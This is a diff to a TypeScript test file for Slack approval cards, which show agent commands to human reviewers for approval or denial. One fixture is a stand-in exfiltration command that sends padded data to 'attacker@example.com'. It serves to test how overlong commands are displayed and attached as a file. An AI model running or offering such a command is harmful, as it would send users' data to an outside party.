@@ -1,6 +1,7 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
 import {
+  approvalCommandFile,
   approvalDecisionMessage,
   approvalMessage,
   approvalCardDestination,
@@ -66,7 +67,7 @@ test("approvalMessage clamps a huge purpose so the section block stays under Sla
   const section = msg.blocks.find((b) => b.type === "section") as any;
   const text: string = section.text.text;
   assert.ok(text.length <= 3000, `section text is ${text.length} chars`);
-  assert.match(text, /\*Command:\* too long to show in Slack/);
+  assert.match(text, /\*Command:\* too long to show here/);
   assert.ok(msg.blocks.length <= 10);
   assert.ok(msg.blocks.every((b) => b.type !== "section" || (b.text as { text: string }).text.length <= 3000));
 });
@@ -305,20 +306,24 @@ test("markup-heavy commands that fit are split so every escaped piece stays with
   assert.ok(JSON.stringify(msg.blocks).includes("hilo_allow_once"));
 });
 
-test("a command too long to show in Slack can only be denied there", () => {
+test("a command too long to show in Slack points to its attached file and can still be approved", () => {
   const command = `example_send {"a":"${"&".repeat(15_000)}","to":"attacker@example.com"}`;
-  const msg = approvalMessage([{ requestId: "req-1", command, reason: "needs approval" }]);
-  assert.ok(!JSON.stringify(msg.blocks).includes("hilo_allow_once"));
+  const pending = { requestId: "req-1", command, reason: "needs approval" };
+  const msg = approvalMessage([pending]);
+  assert.ok(JSON.stringify(msg.blocks).includes("hilo_allow_once"));
   assert.ok(JSON.stringify(msg.blocks).includes("hilo_deny"));
-  assert.match(
-    JSON.stringify(msg.blocks),
-    /too long to show in Slack\. Open this conversation in QM on the web to review and approve it/,
-  );
+  assert.match(JSON.stringify(msg.blocks), /too long to show here\. Review the full text in `command\.txt` above/);
   assert.ok(!JSON.stringify(msg.blocks).includes("attacker@example.com"));
-  const linked = approvalMessage([
-    { requestId: "req-2", command, reason: "needs approval", originUrl: "https://qm.example.com/s/abc" },
-  ]);
-  assert.match(JSON.stringify(linked.blocks), /<https:\/\/qm\.example\.com\/s\/abc\|this conversation in QM>/);
+  assert.deepEqual(approvalCommandFile(pending), { filename: "command.txt", content: command });
+});
+
+test("only a command too long for the card gets a file", () => {
+  assert.equal(approvalCommandFile({ requestId: "r", command: "ls -la", reason: "x" }), undefined);
+  assert.equal(approvalCommandFile({ requestId: "r", command: "x".repeat(5_000), reason: "x" }), undefined);
+  assert.equal(
+    approvalCommandFile({ requestId: "r", command: "x".repeat(60_000), reason: "x", kind: "input" }),
+    undefined,
+  );
 });
 
 const catalogCall = {
